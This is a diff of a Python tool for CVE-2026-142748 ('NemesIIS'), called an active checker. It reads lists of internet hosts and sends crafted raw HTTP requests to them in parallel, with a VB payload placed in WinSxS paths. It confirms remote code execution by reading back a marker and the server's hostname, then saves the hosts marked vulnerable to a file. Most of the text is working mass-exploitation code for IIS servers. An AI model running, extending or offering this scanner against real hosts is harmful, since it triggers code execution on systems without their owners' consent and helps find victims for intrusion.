@@ -1,11 +1,9 @@
 #!/usr/bin/env python3
 """
 NemesIIS-CVE-2026-142748 — multi-target FAST active checker
-===========================================================
+- Prints numbered concise progress for every reachable device
+- Status: VULN / ALIVE / DOWN
 - Active VB marker confirmation (NEMESIIS-RCE:<token>:<hostname>)
-- HTTP/1.1 keep-alive raw socket (no 51x TCP handshake per host)
-- Parses Content-Length / chunked / idle-stop, exits on marker
-- Clean output (only VULN unless --verbose)
 """
 
 import argparse
@@ -41,14 +39,7 @@ SAFE = frozenset(
 )
 
 _print_lock = threading.Lock()
-_verbose = False
-
-
-def log(msg, force=False):
-    if not force and not _verbose:
-        return
-    with _print_lock:
-        print(msg, flush=True)
+_counter_lock = threading.Lock()
 
 
 def log_always(msg):
@@ -71,6 +62,7 @@ class Result:
     port: int | None
     name: str
     base_url: str
+    status: str = "DOWN"         # VULN / ALIVE / DOWN
     vulnerable: bool = False
     winsxs: str | None = None
     device: str | None = None
@@ -101,8 +93,7 @@ def parse_ip(raw):
 def clean_name(v):
     if not v:
         return ""
-    s = re.sub(r"\s+", " ", str(v)).strip()
-    return s[:120]
+    return re.sub(r"\s+", " ", str(v)).strip()[:120]
 
 
 def to_target(entry):
@@ -149,12 +140,9 @@ def to_target(entry):
     if isinstance(domains, list) and domains:
         cands.append(domains[0])
     cands += [
-        http_obj.get("title"),
-        http_obj.get("host"),
-        entry.get("title"),
-        entry.get("product"),
-        entry.get("org"),
-        entry.get("isp"),
+        http_obj.get("title"), http_obj.get("host"),
+        entry.get("title"), entry.get("product"),
+        entry.get("org"), entry.get("isp"),
     ]
 
     name = None
@@ -208,19 +196,16 @@ def load_targets(path):
         else:
             raw.append(obj)
 
-    targets, seen, skipped = [], set(), 0
+    targets, seen = [], set()
     for e in raw:
         try:
             t = to_target(e)
         except Exception:
-            skipped += 1
             continue
         k = (t.ip, t.port)
         if k not in seen:
             seen.add(k)
             targets.append(t)
-    if skipped:
-        log(f"[!] skipped {skipped} invalid record(s)")
     if not targets:
         raise ValueError("no valid targets")
     return targets
@@ -231,16 +216,8 @@ def load_winsxs(path):
         return []
     with open(path, "r", encoding="utf-8-sig", errors="replace") as f:
         raw = f.read()
-    if raw.lstrip().startswith("["):
-        try:
-            data = json.loads(raw)
-            if isinstance(data, list):
-                raw = "\n".join(str(x) for x in data)
-        except Exception:
-            pass
 
-    carriers = []
-    seen = set()
+    carriers, seen = [], set()
     for line in raw.splitlines():
         s = line.split("#", 1)[0].strip().replace("\\", "/")
         if "/WinSxS/" in s:
@@ -249,7 +226,6 @@ def load_winsxs(path):
             seen.add(s)
             carriers.append(s)
 
-    # Smart priority: inbox amd64/x86 first, then others, arm64 last
     def priority(c):
         p = 0
         if "arm64" in c:
@@ -258,17 +234,14 @@ def load_winsxs(path):
             p += 1
         elif "x86" in c:
             p += 2
-        if "netfx-" in c:  # in-box carrier
+        if "netfx-" in c:
             p -= 3
-        if "_4.0.15840" in c or "_4.0.15806" in c or "_4.0.30319" in c:
-            p -= 1
         return p
 
     carriers.sort(key=priority)
     return carriers
 
 
-# --- exact NemesIIS path + payload -----------------------------------------
 def pct(text):
     out = []
     for ch in text:
@@ -300,11 +273,9 @@ def make_segment(body, nonce):
     seg = body + LS + "'" + nonce
     for bad in ("/", "?", "\\", "\r", "\n", "\x00"):
         if bad in seg:
-            raise ValueError(f"forbidden char {bad!r} in payload")
-    if '"' in seg:
-        raise ValueError("ASCII double quote in payload")
+            raise ValueError("bad char in payload")
     if len(seg) > MAX_SEGMENT:
-        raise ValueError(f"segment too long: {len(seg)} > {MAX_SEGMENT}")
+        raise ValueError("segment too long")
     return seg
 
 
@@ -318,7 +289,6 @@ def build_path(target_rel, base_path, segment, dots=DOTS_DEFAULT):
     )
 
 
-# --- Fast keep-alive raw HTTP client ---------------------------------------
 class RawHTTPClient:
     def __init__(self, base_url, verify_tls=False):
         u = urlsplit(base_url)
@@ -358,13 +328,8 @@ class RawHTTPClient:
         return buf
 
     def request(self, path, headers, read_timeout=4.0, marker_check: bytes | None = None):
-        """
-        Sends one HTTP/1.1 keep-alive request and reads response smartly.
-        Returns (status, resp_headers_dict, body_bytes, marker_found).
-        """
         if not self.sock:
             self.connect()
-
         self.sock.settimeout(read_timeout)
 
         lines = [
@@ -377,22 +342,16 @@ class RawHTTPClient:
         ]
         for k, v in headers.items():
             lines.append(f"{k}: {v}")
-        req = ("\r\n".join(lines) + "\r\n\r\n").encode("ascii")
-        self.sock.sendall(req)
+        self.sock.sendall(("\r\n".join(lines) + "\r\n\r\n").encode("ascii"))
 
-        # Read headers
         raw = self._read_until(b"\r\n\r\n", 16384)
         idx = raw.find(b"\r\n\r\n")
         if idx == -1:
-            # Server closed or malformed
-            body = raw
-            found = bool(marker_check and marker_check in body)
+            found = bool(marker_check and marker_check in raw)
             self.close()
-            return 0, {}, body, found
+            return 0, {}, raw, found
 
-        head_bytes = raw[:idx]
-        rest = raw[idx + 4:]
-
+        head_bytes, rest = raw[:idx], raw[idx + 4:]
         head_lines = head_bytes.decode("latin-1", "replace").split("\r\n")
         status = 0
         if head_lines:
@@ -406,24 +365,17 @@ class RawHTTPClient:
                 k, v = h.split(":", 1)
                 rh[k.strip().lower()] = v.strip()
 
-        # If marker already in headers/initial bytes
-        if marker_check and marker_check in rest:
-            return status, rh, rest, True
-
-        conn_hdr = rh.get("connection", "").lower()
-        close_after = "close" in conn_hdr
-        clen = rh.get("content-length")
-        chunked = "chunked" in rh.get("transfer-encoding", "").lower()
-
         body = rest
         found = bool(marker_check and marker_check in body)
-
         if found:
             return status, rh, body, True
 
+        close_after = "close" in rh.get("connection", "").lower()
+        clen = rh.get("content-length")
+        chunked = "chunked" in rh.get("transfer-encoding", "").lower()
+
         if clen and clen.isdigit():
             need = int(clen)
-            # We may already have some
             while len(body) < need:
                 try:
                     data = self.sock.recv(min(8192, need - len(body)))
@@ -437,7 +389,6 @@ class RawHTTPClient:
                     found = True
                     break
         elif chunked:
-            # Read until terminating chunk 0\r\n\r\n or timeout
             while not (b"\r\n0\r\n\r\n" in body or body.endswith(b"0\r\n\r\n")):
                 try:
                     data = self.sock.recv(8192)
@@ -451,9 +402,8 @@ class RawHTTPClient:
                     found = True
                     break
         else:
-            # No length: short idle read
-            self.sock.settimeout(0.4)
-            while len(body) < 16384:
+            self.sock.settimeout(0.3)
+            while len(body) < 8192:
                 try:
                     data = self.sock.recv(4096)
                 except socket.timeout:
@@ -471,97 +421,86 @@ class RawHTTPClient:
         return status, rh, body, found
 
 
-# --- Active check ----------------------------------------------------------
 def check_target(t, carriers, timeout, verify_tls=False):
     res = Result(ip=t.ip, port=t.port, name=t.name, base_url=t.base_url)
     body_text = payload_check_text()
     client = RawHTTPClient(t.base_url, verify_tls=verify_tls)
 
-    # Initial connection: if dead -> abort immediately (huge speedup)
     try:
-        client.connect(connect_timeout=min(4.0, timeout))
+        client.connect(connect_timeout=min(3.0, timeout))
     except Exception as e:
-        res.reason = f"connect failed: {type(e).__name__}: {str(e)[:100]}"
+        res.status = "DOWN"
+        res.reason = f"connect failed: {type(e).__name__}"
         return res
 
     try:
         for winsxs_dir in carriers:
             nonce = uuid.uuid4().hex[:8]
             token = uuid.uuid4().hex
-
             try:
                 segment = make_segment(body_text, nonce)
-            except ValueError as e:
-                res.reason = f"payload build error: {e}"
-                return res
+            except ValueError:
+                continue
 
             target_rel = WINSXS_PREFIX + winsxs_dir + "/default.aspx"
             path = build_path(target_rel, t.base_path, segment)
             marker = (RCE_PREFIX + token + ":").encode("ascii")
 
             try:
-                # Reconnect if server closed keep-alive socket
                 if not client.sock:
                     client.connect(connect_timeout=min(3.0, timeout))
-
                 status, rh, body, found = client.request(
-                    path,
-                    {TOKEN_HEADER: token},
-                    read_timeout=timeout,
-                    marker_check=marker,
+                    path, {TOKEN_HEADER: token},
+                    read_timeout=timeout, marker_check=marker
                 )
-            except (socket.timeout, ConnectionError, OSError) as e:
-                # If the first/current connection fails, try one reconnect;
-                # if that fails too, abort target to avoid 51x timeouts.
+            except Exception:
                 try:
-                    client.connect(connect_timeout=min(3.0, timeout))
+                    client.connect(connect_timeout=min(2.0, timeout))
                     status, rh, body, found = client.request(
-                        path,
-                        {TOKEN_HEADER: token},
-                        read_timeout=timeout,
-                        marker_check=marker,
+                        path, {TOKEN_HEADER: token},
+                        read_timeout=timeout, marker_check=marker
                     )
-                except Exception as e2:
-                    res.details.setdefault("errors", []).append(
-                        f"{winsxs_dir}: {type(e2).__name__}: {str(e2)[:100]}"
-                    )
-                    # Abort remaining 50 carriers if host is unreachable
-                    res.reason = f"connection lost: {type(e2).__name__}"
+                except Exception:
+                    res.status = "DOWN" if res.status == "DOWN" else "ALIVE"
                     return res
+
+            # If we got any HTTP response, the device is reachable
+            if status > 0:
+                res.status = "ALIVE"
 
             if found:
                 text = body.decode("latin-1", "replace")
                 tail = text.split(marker.decode("ascii"), 1)[1]
                 hostname = re.split(r"[\s<>&\"']", tail, maxsplit=1)[0]
 
+                res.status = "VULN"
                 res.vulnerable = True
                 res.winsxs = winsxs_dir
                 res.device = hostname or winsxs_dir
                 res.token = token
-                res.reason = (
-                    f"marker confirmed via {winsxs_dir}; hostname={res.device}"
-                )
+                res.reason = f"{res.device} @ {winsxs_dir}"
                 return res
 
-        res.reason = "active marker probe did not confirm vulnerability"
+        if res.status == "ALIVE":
+            res.reason = "reachable, not vulnerable"
+        else:
+            res.reason = "no response"
         return res
     finally:
         client.close()
 
 
-# --- Output ----------------------------------------------------------------
-def write_output(path, results, vulnerable, total):
+def write_output(path, vulnerable, total):
     parent = os.path.dirname(os.path.abspath(path))
     if parent:
         os.makedirs(parent, exist_ok=True)
 
     if path.lower().endswith(".txt"):
         with open(path, "w", encoding="utf-8") as f:
-            for r in vulnerable:
+            for idx, r in enumerate(vulnerable, 1):
                 target = f"{r.ip}:{r.port}" if r.port else r.ip
                 f.write(
-                    f"{r.device or r.name} | {target} | "
-                    f"winsxs={r.winsxs or '-'} | {r.reason}\n"
+                    f"{idx}- {r.device or r.name} | {target} | {r.winsxs}\n"
                 )
         return
 
@@ -569,28 +508,22 @@ def write_output(path, results, vulnerable, total):
         "tool": "nemesiis-active-check-fast",
         "scanned_at": datetime.datetime.now(datetime.timezone.utc)
         .strftime("%Y-%m-%dT%H:%M:%SZ"),
-        "scan_summary": {
-            "total_targets": total,
-            "vulnerable_count": len(vulnerable),
-        },
+        "total_targets": total,
+        "vulnerable_count": len(vulnerable),
         "vulnerable_devices": [
             {
-                "ip": r.ip, "port": r.port, "name": r.name,
-                "base_url": r.base_url, "vulnerable": r.vulnerable,
-                "winsxs": r.winsxs, "device": r.device,
-                "token": r.token, "reason": r.reason,
-                "details": r.details,
+                "id": idx, "ip": r.ip, "port": r.port, "name": r.name,
+                "device": r.device, "winsxs": r.winsxs,
+                "base_url": r.base_url, "reason": r.reason,
             }
-            for r in vulnerable
+            for idx, r in enumerate(vulnerable, 1)
         ],
     }
     with open(path, "w", encoding="utf-8") as f:
         json.dump(payload, f, indent=2, ensure_ascii=False)
 
 
-# --- CLI -------------------------------------------------------------------
 def main():
-    global _verbose
     p = argparse.ArgumentParser(
         description="Fast active checker for CVE-2026-142748 (NemesIIS)"
     )
@@ -601,11 +534,7 @@ def main():
     p.add_argument("--threads", "-T", type=int, default=32)
     p.add_argument("--timeout", type=float, default=6.0)
     p.add_argument("--verify-tls", action="store_true")
-    p.add_argument("--only-vulnerable", "-v", action="store_true")
-    p.add_argument("--verbose", action="store_true",
-                   help="Show non-vulnerable/failed lines too")
     args = p.parse_args()
-    _verbose = args.verbose
 
     targets = load_targets(args.targets)
     carriers = load_winsxs(args.winsxs)
@@ -614,40 +543,49 @@ def main():
         log_always(f"[!] no WinSxS carriers loaded from {args.winsxs}")
         return 2
 
-    log_always(f"[*] targets: {len(targets)}")
-    log_always(f"[*] WinSxS carriers: {len(carriers)}")
-    log_always(f"[*] timeout: {args.timeout}s, threads: {args.threads}")
+    log_always(f"[*] targets: {len(targets)} | carriers: {len(carriers)} | "
+               f"threads: {args.threads} | timeout: {args.timeout}s")
 
-    results, vulnerable = [], []
+    vulnerable = []
+    done_counter = 0
 
     def work(t):
         return check_target(t, carriers, args.timeout, args.verify_tls)
 
     with concurrent.futures.ThreadPoolExecutor(max_workers=args.threads) as pool:
         futures = [pool.submit(work, t) for t in targets]
-        for i, fut in enumerate(concurrent.futures.as_completed(futures), 1):
+        for fut in concurrent.futures.as_completed(futures):
             try:
                 res = fut.result()
             except Exception as e:
-                log_always(f"[ERR] {e}")
                 continue
 
-            results.append(res)
-            if res.vulnerable:
+            with _counter_lock:
+                done_counter += 1
+                num = done_counter
+
+            tgt = f"{res.ip}:{res.port}" if res.port else res.ip
+
+            if res.status == "VULN":
                 vulnerable.append(res)
-                tgt = f"{res.ip}:{res.port}" if res.port else res.ip
                 log_always(
-                    f"[VULN] {i:>5}/{len(targets)} {tgt:<22} {res.reason}"
+                    f"[{num:>3}/{len(targets)}] VULN   {tgt:<22} -> {res.reason}"
+                )
+            elif res.status == "ALIVE":
+                log_always(
+                    f"[{num:>3}/{len(targets)}] ALIVE  {tgt:<22} -> reachable (not vuln)"
                 )
             else:
-                log(f"[    ] {i:>5}/{len(targets)} {res.ip:<18} {res.reason[:90]}")
+                log_always(
+                    f"[{num:>3}/{len(targets)}] DOWN   {tgt:<22} -> no response"
+                )
 
     vulnerable.sort(key=lambda r: (r.device or r.name or "", r.ip))
-    write_output(args.output, results, vulnerable, len(targets))
+    write_output(args.output, vulnerable, len(targets))
 
     log_always("")
-    log_always(f"[*] vulnerable: {len(vulnerable)}/{len(targets)}")
-    log_always(f"[*] output: {args.output}")
+    log_always(f"[*] Vulnerable: {len(vulnerable)}/{len(targets)}")
+    log_always(f"[*] Saved to  : {args.output}")
     return 0
 
 
